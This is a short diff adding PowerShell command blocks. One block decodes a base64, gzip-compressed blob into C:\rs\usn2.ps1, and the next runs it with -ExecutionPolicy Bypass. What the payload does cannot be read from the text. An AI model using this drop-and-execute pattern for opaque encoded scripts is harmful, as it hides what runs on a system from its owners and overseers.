@@ -1,0 +1,8 @@
+bez-zrzutu
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\usn2.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICAyYOGsCA3VzbjIucHMxAI1UaW/aQBD9zq8YWa6MG9uCgNIUy1Kj9IpyVSFtpRpULfZQtll26R4Qcvz3jg1JSHp+sHd3dvzmvdm39t9orfReYbmSHzSOUaMsMAv2lbRcOgwavqVVb6DNwBkZz7Qase0ghTOcqjnGBxanEJ9h4bRBiN8qXSD4FuI3e9BK4QQX65Tqfb6cIbzmGgur9BI83w4WHtzAqbPxiRPiP/LVSF08/iQ/OE3ecoHDXu+z5hb3hDjHS9us0Qf6CourVqvV9qKAjYogbOyVZVwDvwoaznD5DfpLQ8XSzUVy5kj/FJMDaVGrWR/1nBdo0sbMjQQvwFhmaSgEMwYOr/PXQhxMZ0pT3QvUEkVnOymF8KL9CdN9tNl6TD5KXqgSI5ofMWPr9mdWOwyHj6FJAwEBEfhgNexrZBYrnU1jdUVURo5LC2w1mGidOFuti9UwvgvbMP0jxz9UHiklYF8og++ZLKnwGmoSpreN4FVj7GRtG5Bq0QyvwWdCZM2xcZYLIK/AD4d6+V05LRkB9UKIvysuIQCyT04Gm6O2dGrnioB3us1c4ze8pMAxs8WkWcFFwQmRgY9GDszzHj3N1mXeil+yeDzcCoMweaeVm5m8PUw+MeEwau+EcPvAbF286Y+1mhLFDXLUz/KBGxRmXsnXlvayOp1M1kdB1ov7q4YH91668RZeQPvPgFRfZv7X5IhLcr+ZCW4hiEhfAADBlk9sh1vBata+n3WHcFvRVESiUjpBUQJ1xh8zYTDyaztcg5dlGVh9tZwyiT2o07wUanYZNb1BoSxfnQq17QsZNQU+XuFVB0K7h7Sx4Z1fLkVe2aSzPdxud190dzs73d3oRfQYM+pErSehMAXPFZPF0lIRj6TAvRZeCWknSYcIbFzNY/pZ/Fr97kZvxCroKzbSTDLwOcm9O6Ra9ob69LfwT9CipyUreFWW/0SvNG20Mp8rXg5X3dy4Ef6E7FYTnl5IjhafIhLM33+UjZ+zSfcSgQUAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\usn2.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\usn2.ps1').Length
+XX
+ps <<XX
+powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\usn2.ps1 2>&1 | Out-String -Width 200
+XX
